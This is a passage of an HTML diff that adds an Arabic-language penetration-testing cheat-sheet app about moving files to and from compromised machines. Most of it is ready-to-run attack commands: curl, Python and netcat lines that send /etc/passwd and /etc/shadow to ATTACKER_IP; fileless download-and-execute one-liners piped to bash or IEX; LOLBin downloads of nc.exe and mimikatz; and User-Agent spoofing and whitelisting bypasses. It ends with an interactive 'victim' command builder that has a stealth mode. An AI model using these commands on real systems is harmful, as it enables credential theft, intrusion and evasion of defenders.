+            <div class="method-name"><span class="tag tag-lin">Lin</span> /dev/tcp — بدون أدوات</div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div class="alert alert-warn">💡 لما wget و curl مش موجودين — Bash فقط</div>
+            <div class="highlight-cmd">exec 3<>/dev/tcp/ATTACKER_IP/80
+echo -e "GET /file.sh HTTP/1.1\n\n">&3
+cat <&3</div>
+          </div>
+        </div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
+            <div class="method-name"><span class="tag tag-lin">Lin</span> SCP — عبر SSH</div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div class="cmd-label">تحميل من جهازك للضحية</div>
+            <div class="highlight-cmd">scp user@ATTACKER_IP:/root/tool.sh /tmp/</div>
+            <div class="cmd-label">رفع من الضحية لجهازك</div>
+            <div class="highlight-cmd">scp /etc/passwd user@ATTACKER_IP:/home/user/</div>
+          </div>
+        </div>
+      </div>
+
+      <div class="card">
+        <div class="card-title"><i class="ti ti-upload"></i> Linux — طرق الرفع Upload</div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
+            <div class="method-name"><span class="tag tag-lin">Lin</span> uploadserver + curl</div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div class="cmd-label">على جهازك — شغّل مع HTTPS</div>
+            <div class="highlight-cmd">openssl req -x509 -out server.pem -keyout server.pem -newkey rsa:2048 -nodes -sha256 -subj '/CN=server'
+mkdir https && cd https
+sudo python3 -m uploadserver 443 --server-certificate ~/server.pem</div>
+            <div class="cmd-label">على الضحية — ارفع ملفات متعددة</div>
+            <div class="highlight-cmd">curl -X POST https://ATTACKER_IP/upload -F 'files=@/etc/passwd' -F 'files=@/etc/shadow' --insecure</div>
+          </div>
+        </div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
+            <div class="method-name"><span class="tag tag-lin">Lin</span> Python HTTP Server (للتحميل منك)</div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div class="cmd-label">Python3</div>
+            <div class="highlight-cmd">python3 -m http.server 8000</div>
+            <div class="cmd-label">PHP</div>
+            <div class="highlight-cmd">php -S 0.0.0.0:8000</div>
+            <div class="cmd-label">Ruby</div>
+            <div class="highlight-cmd">ruby -run -ehttpd . -p8000</div>
+            <div class="cmd-label">على جهازك — حمّل من الضحية</div>
+            <div class="highlight-cmd">wget VICTIM_IP:8000/target_file.txt</div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <div id="learn-code" class="learn-content" style="display:none">
+      <div class="card">
+        <div class="card-title"><i class="ti ti-code"></i> نقل الملفات باستخدام لغات البرمجة</div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
+            <div class="method-name"><span class="tag tag-both">Both</span> Python Download</div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div class="cmd-label">Python3</div>
+            <div class="highlight-cmd">python3 -c 'import urllib.request;urllib.request.urlretrieve("http://IP:8000/file","file")'</div>
+            <div class="cmd-label">Python2</div>
+            <div class="highlight-cmd">python2.7 -c 'import urllib;urllib.urlretrieve("http://IP:8000/file","file")'</div>
+            <div class="cmd-label">Python3 Upload</div>
+            <div class="highlight-cmd">python3 -c 'import requests;requests.post("http://ATTACKER:8000/upload",files={"files":open("/etc/passwd","rb")})'</div>
+          </div>
+        </div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
+            <div class="method-name"><span class="tag tag-both">Both</span> PHP Download</div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div class="cmd-label">file_get_contents</div>
+            <div class="highlight-cmd">php -r '$file = file_get_contents("http://IP/file.sh"); file_put_contents("file.sh",$file);'</div>
+            <div class="cmd-label">Fileless pipe to bash</div>
+            <div class="highlight-cmd">php -r '$lines = @file("http://IP/script.sh"); foreach ($lines as $l) { echo $l; }' | bash</div>
+          </div>
+        </div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
+            <div class="method-name"><span class="tag tag-win">Win</span> JavaScript (cscript.exe)</div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div class="cmd-label">أنشئ ملف wget.js</div>
+            <div class="highlight-cmd">var WinHttpReq = new ActiveXObject("WinHttp.WinHttpRequest.5.1");
+WinHttpReq.Open("GET", WScript.Arguments(0), false);
+WinHttpReq.Send();
+BinStream = new ActiveXObject("ADODB.Stream");
+BinStream.Type = 1; BinStream.Open();
+BinStream.Write(WinHttpReq.ResponseBody);
+BinStream.SaveToFile(WScript.Arguments(1));</div>
+            <div class="cmd-label">تنفيذ</div>
+            <div class="highlight-cmd">cscript.exe /nologo wget.js http://IP/file.ps1 file.ps1</div>
+          </div>
+        </div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
+            <div class="method-name"><span class="tag tag-win">Win</span> VBScript (cscript.exe)</div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div class="alert alert-info">📌 بديل قوي لـ JavaScript — بيعمل حتى لو JS مقيّد، يستخدم COM objects مدمجة في Windows</div>
+            <div class="cmd-label">أنشئ ملف wget.vbs</div>
+            <div class="highlight-cmd">dim xHttp: Set xHttp = createobject("Microsoft.XMLHTTP")
+dim bStrm: Set bStrm = createobject("Adodb.Stream")
+xHttp.Open "GET", WScript.Arguments.Item(0), False
+xHttp.Send
+with bStrm
+    .type = 1
+    .open
+    .write xHttp.responseBody
+    .savetofile WScript.Arguments.Item(1), 2
+end with</div>
+            <div class="cmd-label">تنفيذ</div>
+            <div class="highlight-cmd">cscript.exe /nologo wget.vbs http://ATTACKER_IP:8000/FILE FILE</div>
+            <div class="warn-box"><i class="ti ti-alert-triangle"></i> <span>تأكد أن ملف wget.vbs موجود في نفس المسار الحالي — استخدم مسار كامل لو لازم</span></div>
+          </div>
+        </div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
+            <div class="method-name"><span class="tag tag-both">Both</span> Ruby / Perl</div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div class="cmd-label">Ruby</div>
+            <div class="highlight-cmd">ruby -e 'require "net/http"; File.write("file.sh", Net::HTTP.get(URI.parse("http://IP/file.sh")))'</div>
+            <div class="cmd-label">Perl</div>
+            <div class="highlight-cmd">perl -e 'use LWP::Simple; getstore("http://IP/file.sh", "file.sh");'</div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <div id="learn-misc" class="learn-content" style="display:none">
+      <div class="card">
+        <div class="card-title"><i class="ti ti-network"></i> Netcat / Ncat / PowerShell Session</div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
+            <div class="method-name"><span class="tag tag-both">Both</span> Netcat — الضحية يستقبل</div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div class="alert alert-info">📌 الضحية يفتح بورت ويستنى</div>
+            <div class="cmd-label">على الضحية — فتح بورت للاستقبال</div>
+            <div class="highlight-cmd">nc -l -p 8000 > file.exe
+# أو Ncat:
+ncat -l -p 8000 --recv-only > file.exe</div>
+            <div class="cmd-label">على جهازك — إرسال الملف</div>
+            <div class="highlight-cmd">nc -q 0 VICTIM_IP 8000 < file.exe
+# أو Ncat:
+ncat --send-only VICTIM_IP 8000 < file.exe</div>
+          </div>
+        </div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
+            <div class="method-name"><span class="tag tag-both">Both</span> Netcat — جهازك يستقبل (Firewall bypass)</div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div class="alert alert-warn">💡 لما فايروول بيمنع الاتصال للضحية — جهازك هو اللي يفتح الـ port</div>
+            <div class="cmd-label">على جهازك — افتح بورت وابعت الملف</div>
+            <div class="highlight-cmd">sudo nc -l -p 443 -q 0 < file.exe
+# أو Ncat:
+sudo ncat -l -p 443 --send-only < file.exe</div>
+            <div class="cmd-label">على الضحية — اتصل واستقبل</div>
+            <div class="highlight-cmd">nc ATTACKER_IP 443 > file.exe
+# أو بدون nc (Bash فقط):
+cat < /dev/tcp/ATTACKER_IP/443 > file.exe</div>
+          </div>
+        </div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
+            <div class="method-name"><span class="tag tag-win">Win</span> PowerShell Remoting (WinRM)</div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div class="alert alert-info">📌 لما HTTP/HTTPS/SMB كلهم مقفولين — Port 5985/5986</div>
+            <div class="cmd-label">إنشاء Session</div>
+            <div class="highlight-cmd">$Session = New-PSSession -ComputerName TARGET_PC</div>
+            <div class="cmd-label">نسخ ملف للـ Session</div>
+            <div class="highlight-cmd">Copy-Item -Path C:\file.txt -ToSession $Session -Destination C:\Users\Admin\Desktop\</div>
+            <div class="cmd-label">نسخ ملف من الـ Session</div>
+            <div class="highlight-cmd">Copy-Item -Path "C:\Users\Admin\Desktop\data.txt" -Destination C:\ -FromSession $Session</div>
+          </div>
+        </div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
+            <div class="method-name"><span class="tag tag-win">Win</span> RDP File Transfer</div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div class="cmd-label">xfreerdp مع مشاركة فولدر</div>
+            <div class="highlight-cmd">xfreerdp /v:TARGET_IP /d:DOMAIN /u:admin /p:'Password' /drive:linux,/home/user/files</div>
+            <div class="cmd-label">rdesktop</div>
+            <div class="highlight-cmd">rdesktop TARGET_IP -d DOMAIN -u admin -p 'Password' -r disk:share='/home/user/files'</div>
+            <div class="info-box">🔗 للوصول للفولدر من داخل الـ RDP: <code>\\tsclient\share</code></div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <div id="learn-lol" class="learn-content" style="display:none">
+      <div class="card">
+        <div class="card-title"><i class="ti ti-spy"></i> Living off the Land — LOLBAS & GTFOBins</div>
+        <div class="alert alert-warn">💡 استخدم الأدوات الأصلية في الجهاز للهروب من الـ Antivirus والـ Whitelisting</div>
+
+        <div class="comparison-grid">
+          <div style="background:var(--bg-card2);border:1px solid var(--border);border-radius:var(--radius-lg);padding:1rem">
+            <div style="font-weight:600;margin-bottom:.75rem;color:var(--accent-blue)">
+              <i class="ti ti-brand-windows"></i> LOLBAS (Windows)
+            </div>
+            <div class="cmd-label">CertReq.exe — Upload</div>
+            <div class="highlight-cmd">certreq.exe -Post -config http://ATTACKER_IP:8000/ c:\windows\win.ini</div>
+            <div class="cmd-label">Certutil — Download</div>
+            <div class="highlight-cmd">certutil.exe -verifyctl -split -f http://IP:8000/nc.exe</div>
+            <div class="cmd-label">Bitsadmin — Download</div>
+            <div class="highlight-cmd">bitsadmin /transfer job /priority foreground http://IP:8000/nc.exe C:\Temp\nc.exe</div>
+            <div class="cmd-label">BITS PowerShell</div>
+            <div class="highlight-cmd">Import-Module bitstransfer
+Start-BitsTransfer -Source "http://IP:8000/nc.exe" -Destination "C:\Temp\nc.exe"</div>
+            <div class="cmd-label">GfxDownloadWrapper.exe</div>
+            <div class="highlight-cmd">GfxDownloadWrapper.exe "http://IP/file.exe" "C:\Temp\file.exe"</div>
+          </div>
+          <div style="background:var(--bg-card2);border:1px solid var(--border);border-radius:var(--radius-lg);padding:1rem">
+            <div style="font-weight:600;margin-bottom:.75rem;color:var(--accent-yellow)">
+              <i class="ti ti-brand-ubuntu"></i> GTFOBins (Linux)
+            </div>
+            <div class="cmd-label">OpenSSL — نقل مشفر (مثل nc)</div>
+            <div class="highlight-cmd"># على جهازك:
+openssl req -newkey rsa:2048 -nodes -keyout key.pem -x509 -days 365 -out cert.pem
+openssl s_server -quiet -accept 80 -cert cert.pem -key key.pem < /tmp/file.sh
+
+# على الضحية:
+openssl s_client -connect ATTACKER_IP:80 -quiet > file.sh</div>
+            <div class="info-box">🔗 <a href="https://gtfobins.github.io" style="color:var(--accent-blue)">gtfobins.github.io</a> — ابحث بـ +file download أو +file upload</div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <div id="learn-enc" class="learn-content" style="display:none">
+      <div class="card">
+        <div class="card-title"><i class="ti ti-lock"></i> تشفير الملفات قبل النقل</div>
+        <div class="alert alert-danger">🔐 مهم جداً — أي ملفات حساسة لازم تتشفر قبل ما تتنقل</div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
+            <div class="method-name"><span class="tag tag-win">Win</span> AES Encryption — PowerShell</div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div class="cmd-label">تحميل السكريبت</div>
+            <div class="highlight-cmd">IEX(New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/juliourena/plaintext/master/Powershell/Invoke-AESEncryption.ps1')</div>
+            <div class="cmd-label">تشفير ملف</div>
+            <div class="highlight-cmd">Import-Module .\Invoke-AESEncryption.ps1
+Invoke-AESEncryption -Mode Encrypt -Key "p4ssw0rd" -Path .\scan-results.txt
+# ينتج ملف: scan-results.txt.aes</div>
+            <div class="cmd-label">فك التشفير</div>
+            <div class="highlight-cmd">Invoke-AESEncryption -Mode Decrypt -Key "p4ssw0rd" -Path .\scan-results.txt.aes</div>
+          </div>
+        </div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
+            <div class="method-name"><span class="tag tag-lin">Lin</span> OpenSSL AES-256</div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div class="cmd-label">تشفير</div>
+            <div class="highlight-cmd">openssl enc -aes256 -iter 100000 -pbkdf2 -in /etc/passwd -out passwd.enc</div>
+            <div class="cmd-label">فك التشفير</div>
+            <div class="highlight-cmd">openssl enc -d -aes256 -iter 100000 -pbkdf2 -in passwd.enc -out passwd</div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <div id="learn-detect" class="learn-content" style="display:none">
+      <div class="card">
+        <div class="card-title"><i class="ti ti-radar-2" style="color:var(--accent-red)"></i> Section 9 — Detection</div>
+        <div class="alert alert-warn">
+          <i class="ti ti-shield-exclamation"></i>
+          <span>فهم كيف يكتشف الـ Defenders نقل الملفات — مهم جداً لتجنب الاكتشاف</span>
+        </div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
+            <div class="method-name"><span class="tag tag-win">Win</span> User-Agent Strings — كيف يُكتشف كل Tool</div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div class="alert alert-info"><i class="ti ti-bulb"></i> <span>كل HTTP client له User-Agent مميز — الـ Defenders بيبنوا whitelist للـ UAs الشرعية ويرصدون الشاذ</span></div>
+            <div style="margin-bottom:.75rem">
+              <div class="cmd-label"><i class="ti ti-eye"></i> User-Agents المعروفة للـ Blue Team:</div>
+              <div class="ua-row"><span class="ua-tool">Invoke-WebRequest</span><span class="ua-val">Mozilla/5.0 (Windows NT; Windows NT 10.0; en-US) WindowsPowerShell/5.1.14393.0</span><span class="ua-badge">مكتشف</span></div>
+              <div class="ua-row"><span class="ua-tool">WinHttpRequest</span><span class="ua-val">Mozilla/4.0 (compatible; Win32; WinHttp.WinHttpRequest.5)</span><span class="ua-badge">مكتشف</span></div>
+              <div class="ua-row"><span class="ua-tool">Msxml2.XMLHTTP</span><span class="ua-val">Mozilla/4.0 (compatible; MSIE 7.0; Windows NT 10.0; Trident/7.0)</span><span class="ua-badge">مكتشف</span></div>
+              <div class="ua-row"><span class="ua-tool">Certutil</span><span class="ua-val">Microsoft-CryptoAPI/10.0</span><span class="ua-badge">مكتشف</span></div>
+              <div class="ua-row"><span class="ua-tool">BITS</span><span class="ua-val">Microsoft BITS/7.8</span><span class="ua-badge">مكتشف</span></div>
+              <div class="ua-row"><span class="ua-tool">Chrome (مخفي)</span><span class="ua-val">Mozilla/5.0 (Windows NT; Windows NT 10.0; en-US) AppleWebKit/534.6 Chrome/7.0</span><span class="ua-badge safe">آمن نسبياً</span></div>
+            </div>
+            <div class="warn-box"><i class="ti ti-alert-triangle"></i> <span>BITS بيبعت <strong>HEAD request</strong> أولاً قبل الـ GET — نمط مختلف عن المتصفح العادي</span></div>
+          </div>
+        </div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
+            <div class="method-name"><i class="ti ti-list-search" style="color:var(--accent-cyan)"></i> Whitelisting vs Blacklisting</div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div style="display:grid;grid-template-columns:1fr 1fr;gap:.85rem;margin-bottom:.75rem">
+              <div style="background:#0d1117;border:1px solid #ff7b7225;border-radius:var(--radius-lg);padding:1rem">
+                <div style="font-weight:700;color:var(--accent-red);margin-bottom:.6rem;font-size:.85rem"><i class="ti ti-x"></i> Blacklisting — ضعيف</div>
+                <div style="font-size:.8rem;color:var(--text-muted);line-height:1.7">
+                  • سهل التحايل بتغيير الـ case<br>
+                  • مثال: <code style="color:#7ee787;font-family:var(--font-mono)">CeRtUtIl</code> يتجاوز الـ blacklist<br>
+                  • يحتاج تحديث مستمر<br>
+                  • لا يصلح ضد الأدوات الجديدة
+                </div>
+              </div>
+              <div style="background:#0d1117;border:1px solid #3fb95025;border-radius:var(--radius-lg);padding:1rem">
+                <div style="font-weight:700;color:var(--accent-green);margin-bottom:.6rem;font-size:.85rem"><i class="ti ti-check"></i> Whitelisting — قوي</div>
+                <div style="font-size:.8rem;color:var(--text-muted);line-height:1.7">
+                  • يسمح فقط للـ binaries المعروفة<br>
+                  • أي شيء خارج القائمة = تنبيه فوري<br>
+                  • يحتاج وقت إعداد في البداية<br>
+                  • أقوى حماية على المدى الطويل
+                </div>
+              </div>
+            </div>
+            <div class="info-box"><i class="ti ti-bulb"></i> <span>بناء whitelist للـ binaries المسموح بها في البيئة + hunting على الـ User-Agents الشاذة = أقوى طبقتين دفاع ضد نقل الملفات الخبيث</span></div>
+          </div>
+        </div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
+            <div class="method-name"><i class="ti ti-device-analytics" style="color:var(--accent-purple)"></i> SIEM Detection — كيف يبحث الـ Blue Team</div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div class="alert alert-warn"><i class="ti ti-info-circle"></i> <span>Organizations بتبني قوائم الـ User-Agents الشرعية وتحطها في SIEM لفلترة الترافيك الطبيعي</span></div>
+            <div style="font-size:.83rem;color:var(--text-muted);line-height:1.75;margin-bottom:.75rem">
+              الـ SIEM بيجمع كل الـ HTTP traffic ويقارنه بالـ whitelist:<br>
+              <span style="color:#79c0ff">✦</span> User-Agents للـ OS processes المعروفة<br>
+              <span style="color:#79c0ff">✦</span> User-Agents لـ Windows Update + Antivirus updates<br>
+              <span style="color:#79c0ff">✦</span> أي UA غير معروف = تنبيه للتحقيق
+            </div>
+            <div class="cmd-label"><i class="ti ti-terminal"></i> أمثلة على نقل الملفات من Command Line (قابلة للاكتشاف):</div>
+            <div class="highlight-cmd"># Invoke-WebRequest — ظاهر في الـ HTTP logs
+Invoke-WebRequest http://10.10.10.32/nc.exe -OutFile "C:\Users\Public\nc.exe"
+Invoke-RestMethod http://10.10.10.32/nc.exe -OutFile "C:\Users\Public\nc.exe"</div>
+            <div class="highlight-cmd"># Certutil — مكتشف بالـ AMSI + User-Agent واضح
+certutil -urlcache -split -f http://10.10.10.32/nc.exe
+certutil -verifyctl -split -f http://10.10.10.32/nc.exe</div>
+            <div class="highlight-cmd"># BITS — يبدأ بـ HEAD request مميز
+Import-Module bitstransfer
+Start-BitsTransfer 'http://10.10.10.32/nc.exe' $env:temp\t</div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <div id="learn-evade" class="learn-content" style="display:none">
+      <div class="card">
+        <div class="card-title"><i class="ti ti-ghost" style="color:var(--accent-cyan)"></i> Section 10 — Evading Detection</div>
+        <div class="alert alert-danger">
+          <i class="ti ti-alert-triangle"></i>
+          <span>للاستخدام في CTF وبيئات HTB المصرح بها فقط — فهم هذه التقنيات ضروري لكل Pentester</span>
+        </div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
+            <div class="method-name"><span class="tag tag-win">Win</span> تغيير الـ User-Agent — Invoke-WebRequest</div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div class="alert alert-warn"><i class="ti ti-eye-off"></i> <span>لو الـ Defenders عندهم blacklist للـ PowerShell UA — غيّره لـ UA متصفح حقيقي</span></div>
+            <div class="cmd-label"><i class="ti ti-list"></i> استعرض كل الـ User-Agents المتاحة في PowerShell:</div>
+            <div class="highlight-cmd">[Microsoft.PowerShell.Commands.PSUserAgent].GetProperties() | Select-Object Name,@{label="User Agent";Expression={[Microsoft.PowerShell.Commands.PSUserAgent]::$($_.Name)}} | fl</div>
+            <div style="background:#040810;border:1px solid #21262d;border-radius:var(--radius);padding:.7rem .9rem;margin:.5rem 0;font-family:var(--font-mono);font-size:.78rem;direction:ltr;text-align:left;color:#8b949e">
+              <span style="color:#e3b341">InternetExplorer:</span> Mozilla/5.0 (compatible; MSIE 9.0; Windows NT; Windows NT 10.0; en-US)<br>
+              <span style="color:#e3b341">FireFox:         </span> Mozilla/5.0 (Windows NT; Windows NT 10.0; en-US) Gecko/20100401 Firefox/4.0<br>
+              <span style="color:#58a6ff">Chrome:          </span> Mozilla/5.0 (Windows NT; Windows NT 10.0; en-US) AppleWebKit/534.6 Chrome/7.0.500.0<br>
+              <span style="color:#e3b341">Opera:           </span> Opera/9.70 (Windows NT; Windows NT 10.0; en-US) Presto/2.2.1<br>
+              <span style="color:#e3b341">Safari:          </span> Mozilla/5.0 (Windows NT; Windows NT 10.0; en-US) AppleWebKit/533.16 Version/5.0
+            </div>
+            <div class="cmd-label"><i class="ti ti-download"></i> تحميل باستخدام Chrome User-Agent:</div>
+            <div class="highlight-cmd"># استخدام Chrome UA بدل الـ PowerShell default UA
+$UserAgent = [Microsoft.PowerShell.Commands.PSUserAgent]::Chrome
+Invoke-WebRequest http://ATTACKER_IP/nc.exe -UserAgent $UserAgent -OutFile "C:\Users\Public\nc.exe"</div>
+            <div class="success-box"><i class="ti ti-check"></i> <span>النتيجة: الـ server يشوف Chrome UA بدل PowerShell UA — يمر على الـ blacklist</span></div>
+          </div>
+        </div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
+            <div class="method-name"><i class="ti ti-trees" style="color:var(--accent-green)"></i> LOLBAS — Living Off The Land (Windows)</div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div class="alert alert-success"><i class="ti ti-shield"></i> <span>LOLBins هي binaries موجودة على الجهاز أصلاً — مسموح بها في الـ Application Whitelisting</span></div>
+            <div class="cmd-label"><i class="ti ti-download"></i> GfxDownloadWrapper.exe — Intel Graphics Driver</div>
+            <div class="highlight-cmd"># موجود على بعض أجهزة Windows — بيحمل ملفات config بشكل دوري
+# يُستخدم لتحميل ملفات دون رصد
+GfxDownloadWrapper.exe "http://ATTACKER_IP/mimikatz.exe" "C:\Temp\nc.exe"</div>
+            <div class="cmd-label"><i class="ti ti-link"></i> مصدر LOLBins الشامل:</div>
+            <div class="info-box"><i class="ti ti-external-link"></i> <span><a href="https://lolbas-project.github.io/" target="_blank" style="color:var(--accent-blue)">lolbas-project.github.io</a> — ابحث بـ "file download" أو "file upload" — أكثر من 100 binary موثق</span></div>
+            <div class="warn-box"><i class="ti ti-alert-triangle"></i> <span>Certutil مكتشف بالـ AMSI في Windows الحديث — استخدم LOLBins أقل شهرة</span></div>
+          </div>
+        </div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
+            <div class="method-name"><i class="ti ti-brand-ubuntu" style="color:var(--accent-yellow)"></i> GTFOBins — Living Off The Land (Linux)</div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div class="alert alert-info"><i class="ti ti-info-circle"></i> <span>GTFOBins = نفس فكرة LOLBAS لكن على Linux — ~40 binary مثبّت بشكل افتراضي على معظم الأنظمة</span></div>
+            <div class="cmd-label"><i class="ti ti-download"></i> أمثلة تنزيل بدون wget/curl:</div>
+            <div class="highlight-cmd"># OpenSSL — نقل مشفر يشبه HTTPS
+openssl s_client -connect ATTACKER_IP:443 -quiet > file.sh
+
+# Bash /dev/tcp — مدمج في bash
+exec 3<>/dev/tcp/ATTACKER_IP/80
+echo -e "GET /file HTTP/1.1\nHost: ATTACKER_IP\n\n">&3
+cat <&3 > file
+
+# Python — إذا كان متاحاً
+python3 -c 'import urllib.request; urllib.request.urlretrieve("http://IP/f","f")'</div>
+            <div class="info-box"><i class="ti ti-external-link"></i> <span><a href="https://gtfobins.github.io/" target="_blank" style="color:var(--accent-blue)">gtfobins.github.io</a> — filter بـ "file download" أو "file upload"</span></div>
+          </div>
+        </div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
+            <div class="method-name"><i class="ti ti-checklist" style="color:var(--accent-purple)"></i> Closing Thoughts — استراتيجية التهرب الشاملة</div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div style="font-size:.83rem;color:var(--text-muted);line-height:1.85;margin-bottom:.75rem">
+              في كل مهمة، فكّر في هذه النقاط بالترتيب:
+            </div>
+            <div style="display:grid;gap:.5rem">
+              <div style="background:#0d1117;border:1px solid #21262d;border-radius:var(--radius);padding:.75rem;font-size:.82rem;display:flex;gap:.65rem;align-items:flex-start">
+                <span style="color:var(--accent-blue);font-weight:700;font-family:var(--font-mono)">01</span>
+                <span style="color:#cdd6f4;line-height:1.6">جرّب <strong>SCP/HTTPS</strong> أولاً — كل الترافيك مشفر ومش لافت للانتباه</span>
+              </div>
+              <div style="background:#0d1117;border:1px solid #21262d;border-radius:var(--radius);padding:.75rem;font-size:.82rem;display:flex;gap:.65rem;align-items:flex-start">
+                <span style="color:var(--accent-blue);font-weight:700;font-family:var(--font-mono)">02</span>
+                <span style="color:#cdd6f4;line-height:1.6">لو HTTP فقط — غيّر الـ <strong>User-Agent</strong> لـ Chrome أو Firefox</span>
+              </div>
+              <div style="background:#0d1117;border:1px solid #21262d;border-radius:var(--radius);padding:.75rem;font-size:.82rem;display:flex;gap:.65rem;align-items:flex-start">
+                <span style="color:var(--accent-blue);font-weight:700;font-family:var(--font-mono)">03</span>
+                <span style="color:#cdd6f4;line-height:1.6">لو Application Whitelisting — ابحث عن <strong>LOLBin/GTFOBin</strong> مناسب</span>
+              </div>
+              <div style="background:#0d1117;border:1px solid #21262d;border-radius:var(--radius);padding:.75rem;font-size:.82rem;display:flex;gap:.65rem;align-items:flex-start">
+                <span style="color:var(--accent-blue);font-weight:700;font-family:var(--font-mono)">04</span>
+                <span style="color:#cdd6f4;line-height:1.6">لو AV شغّال — استخدم <strong>Fileless</strong> (في الميموري فقط)</span>
+              </div>
+              <div style="background:#0d1117;border:1px solid #21262d;border-radius:var(--radius);padding:.75rem;font-size:.82rem;display:flex;gap:.65rem;align-items:flex-start">
+                <span style="color:var(--accent-blue);font-weight:700;font-family:var(--font-mono)">05</span>
+                <span style="color:#cdd6f4;line-height:1.6">الملاذ الأخير: <strong>Base64</strong> — يعمل دائماً بدون شبكة</span>
+              </div>
+            </div>
+            <div class="info-box" style="margin-top:.85rem"><i class="ti ti-trophy"></i> <span>ابحث دايماً عن <strong>LOLBin أو GTFOBin جديد</strong> في كل مهمة — توسيع معرفتك بهذه الأدوات هو ما يميز الـ Pentester المحترف</span></div>
+          </div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div id="assist-section" class="section">
+    <div class="nav-bar">
+      <button class="back-btn" onclick="showSection('home')"><i class="ti ti-arrow-right"></i> رجوع</button>
+      <div class="section-title"><i class="ti ti-terminal-2" style="color:var(--accent-green)"></i> المساعد الفعلي</div>
+    </div>
+
+    <!-- Dynamic Inputs Bar -->
+    <div class="inputs-bar">
+      <span class="inputs-bar-label"><i class="ti ti-adjustments-horizontal"></i> إعدادات سريعة:</span>
+      <div style="display:flex;align-items:center;gap:.4rem;flex:1;min-width:120px">
+        <span style="font-size:.72rem;color:var(--text-muted);white-space:nowrap;font-family:var(--font-mono)">IP:</span>
+        <input class="dyn-input" id="dyn-ip" placeholder="10.10.14.5" oninput="updateDynamic()" style="flex:1;min-width:100px">
+      </div>
+      <div style="display:flex;align-items:center;gap:.4rem">
+        <span style="font-size:.72rem;color:var(--text-muted);white-space:nowrap;font-family:var(--font-mono)">Port:</span>
+        <input class="dyn-input" id="dyn-port" placeholder="8000" oninput="updateDynamic()" style="width:70px">
+      </div>
+      <div style="display:flex;align-items:center;gap:.4rem;flex:1;min-width:100px">
+        <span style="font-size:.72rem;color:var(--text-muted);white-space:nowrap;font-family:var(--font-mono)">File:</span>
+        <input class="dyn-input" id="dyn-file" placeholder="nc.exe" oninput="updateDynamic()" style="flex:1;min-width:80px">
+      </div>
+      <div class="inputs-divider"></div>
+      <div class="stealth-toggle" id="stealth-btn" onclick="toggleStealth()">
+        <div class="stealth-track"><div class="stealth-thumb"></div></div>
+        <span class="stealth-lbl"><i class="ti ti-ghost" style="font-size:.9rem"></i> Stealth Mode</span>
+      </div>
+    </div>
+
+    <div id="assist-step1">
+      <div class="card">
+        <div class="card-title"><i class="ti ti-device-laptop"></i> ما هو نظام جهاز الضحية؟</div>
+        <div class="option-grid">
+          <div class="option-btn" onclick="selectOS('windows')">
+            <i class="ti ti-brand-windows opt-icon"></i>
+            <div class="opt-label">Windows</div>
+            <div class="opt-sub">CMD / PowerShell</div>
+          </div>
